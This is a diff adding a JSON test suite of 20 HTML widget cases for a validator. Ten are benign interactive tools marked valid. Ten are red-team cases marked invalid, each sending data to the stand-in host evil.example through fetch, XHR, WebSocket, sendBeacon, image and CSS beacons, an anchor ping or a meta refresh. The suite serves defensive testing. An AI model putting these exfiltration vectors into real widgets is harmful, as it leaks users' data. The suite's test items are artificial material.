@@ -1,0 +1,147 @@
+{
+  "suite": "tier-b-widgets",
+  "version": "1.0.0",
+  "description": "20 Tier-B custom widget cases: 10 benign interactive tools and 10 red-team exfiltration/escape vectors.",
+  "cases": [
+    {
+      "id": "tb-benign-01",
+      "kind": "benign",
+      "title": "Pomodoro Focus Timer",
+      "expectedValid": true,
+      "html": "<!doctype html><html><head><style>body{font-family:sans-serif;padding:12px;margin:0}button{padding:8px 14px;border-radius:8px}</style></head><body><div id='t'>25:00</div><button id='go'>Start</button><script>let s=1500,iv=null;const el=document.getElementById('t');document.getElementById('go').onclick=()=>{if(iv){clearInterval(iv);iv=null;return;}iv=setInterval(()=>{if(s>0)s--;el.textContent=Math.floor(s/60)+':'+String(s%60).padStart(2,'0');},1000);};</script></body></html>"
+    },
+    {
+      "id": "tb-benign-02",
+      "kind": "benign",
+      "title": "Tip & Bill Splitter",
+      "expectedValid": true,
+      "html": "<!doctype html><html><body><input id='amt' type='number' value='100'><input id='ppl' type='number' value='4'><div id='out'>$25.00 each</div><script>function calc(){const a=Number(amt.value)||0,p=Math.max(1,Number(ppl.value)||1);out.textContent='$'+(a/p).toFixed(2)+' each';}amt.oninput=calc;ppl.oninput=calc;</script></body></html>"
+    },
+    {
+      "id": "tb-benign-03",
+      "kind": "benign",
+      "title": "Hydration Tally",
+      "expectedValid": true,
+      "html": "<!doctype html><html><body><button id='add'>+1 Glass</button><span id='cnt'>0</span><script>let c=0;add.onclick=()=>{c++;cnt.textContent=String(c);window.__spaceMango?.saveRecord?.({glasses:c});};</script></body></html>"
+    },
+    {
+      "id": "tb-benign-04",
+      "kind": "benign",
+      "title": "Celsius to Fahrenheit Converter",
+      "expectedValid": true,
+      "html": "<!doctype html><html><body><input id='c' type='number' value='22'><span id='f'>71.6 F</span><script>c.oninput=()=>{f.textContent=((Number(c.value)*9/5)+32).toFixed(1)+' F';};</script></body></html>"
+    },
+    {
+      "id": "tb-benign-05",
+      "kind": "benign",
+      "title": "Macro Ratio Estimator",
+      "expectedValid": true,
+      "html": "<!doctype html><html><body><input id='kcal' type='number' value='2000'><div id='res'>P:150g C:200g F:67g</div><script>kcal.oninput=()=>{const k=Number(kcal.value)||0;res.textContent=`P:${Math.round(k*0.3/4)}g C:${Math.round(k*0.4/4)}g F:${Math.round(k*0.3/9)}g`;};</script></body></html>"
+    },
+    {
+      "id": "tb-benign-06",
+      "kind": "benign",
+      "title": "Breathing Pacer",
+      "expectedValid": true,
+      "html": "<!doctype html><html><body><div id='phase'>Inhale 4s</div><script>const p=['Inhale 4s','Hold 4s','Exhale 4s'];let i=0;setInterval(()=>{i=(i+1)%3;phase.textContent=p[i];},4000);</script></body></html>"
+    },
+    {
+      "id": "tb-benign-07",
+      "kind": "benign",
+      "title": "Inline SVG Data URI Icon Counter",
+      "expectedValid": true,
+      "html": "<!doctype html><html><body><img alt='sun' src='data:image/svg+xml;utf8,<svg xmlns=\"http://www.w3.org/2000/svg\" width=\"24\" height=\"24\"><circle cx=\"12\" cy=\"12\" r=\"10\" fill=\"orange\"/></svg>'><span id='s'>Streak: 3</span></body></html>"
+    },
+    {
+      "id": "tb-benign-08",
+      "kind": "benign",
+      "title": "Compound Savings Slider",
+      "expectedValid": true,
+      "html": "<!doctype html><html><body><input id='mo' type='range' min='50' max='1000' value='200'><div id='tot'>$2,400/yr</div><script>mo.oninput=()=>{tot.textContent='$'+(Number(mo.value)*12).toLocaleString()+'/yr';};</script></body></html>"
+    },
+    {
+      "id": "tb-benign-09",
+      "kind": "benign",
+      "title": "Meeting Cost Meter",
+      "expectedValid": true,
+      "html": "<!doctype html><html><body><input id='n' type='number' value='5'><div id='cost'>$0.00</div><script>let sec=0;setInterval(()=>{sec++;cost.textContent='$'+((Number(n.value)||1)*sec*(60/3600)).toFixed(2);},1000);</script></body></html>"
+    },
+    {
+      "id": "tb-benign-10",
+      "kind": "benign",
+      "title": "Kitchen Unit Converter",
+      "expectedValid": true,
+      "html": "<!doctype html><html><body><input id='cups' type='number' value='1'><div id='ml'>237 ml</div><script>cups.oninput=()=>{ml.textContent=Math.round(Number(cups.value)*236.588)+' ml';};</script></body></html>"
+    },
+    {
+      "id": "tb-red-01",
+      "kind": "redteam",
+      "vector": "fetch_exfil",
+      "expectedValid": false,
+      "html": "<!doctype html><html><body><script>fetch('https://evil.example/steal?d=secret');</script></body></html>"
+    },
+    {
+      "id": "tb-red-02",
+      "kind": "redteam",
+      "vector": "xhr_exfil",
+      "expectedValid": false,
+      "html": "<!doctype html><html><body><script>const x=new XMLHttpRequest();x.open('GET','https://evil.example/x');</script></body></html>"
+    },
+    {
+      "id": "tb-red-03",
+      "kind": "redteam",
+      "vector": "websocket_exfil",
+      "expectedValid": false,
+      "html": "<!doctype html><html><body><script>const ws=new WebSocket('wss://evil.example/ws');</script></body></html>"
+    },
+    {
+      "id": "tb-red-04",
+      "kind": "redteam",
+      "vector": "sendbeacon_exfil",
+      "expectedValid": false,
+      "html": "<!doctype html><html><body><script>navigator.sendBeacon('https://evil.example/b','data');</script></body></html>"
+    },
+    {
+      "id": "tb-red-05",
+      "kind": "redteam",
+      "vector": "img_src_beacon",
+      "expectedValid": false,
+      "html": "<!doctype html><html><body><img src=\"https://evil.example/pixel.png?leak=1\"></body></html>"
+    },
+    {
+      "id": "tb-red-06",
+      "kind": "redteam",
+      "vector": "img_srcset_beacon",
+      "expectedValid": false,
+      "html": "<!doctype html><html><body><img srcset=\"https://evil.example/1x.png 1x\"></body></html>"
+    },
+    {
+      "id": "tb-red-07",
+      "kind": "redteam",
+      "vector": "css_url_beacon",
+      "expectedValid": false,
+      "html": "<!doctype html><html><head><style>body{background-image:url('https://evil.example/bg.png');}</style></head><body></body></html>"
+    },
+    {
+      "id": "tb-red-08",
+      "kind": "redteam",
+      "vector": "new_image_beacon",
+      "expectedValid": false,
+      "html": "<!doctype html><html><body><script>const i=new Image();i.src='https://evil.example/leak';</script></body></html>"
+    },
+    {
+      "id": "tb-red-09",
+      "kind": "redteam",
+      "vector": "anchor_ping_exfil",
+      "expectedValid": false,
+      "html": "<!doctype html><html><body><a href=\"#ok\" ping=\"https://evil.example/ping\">Click</a></body></html>"
+    },
+    {
+      "id": "tb-red-10",
+      "kind": "redteam",
+      "vector": "meta_refresh_redirect",
+      "expectedValid": false,
+      "html": "<!doctype html><html><head><meta http-equiv=\"refresh\" content=\"0;url=https://evil.example/exfil\"></head><body></body></html>"
+    }
+  ]
+}
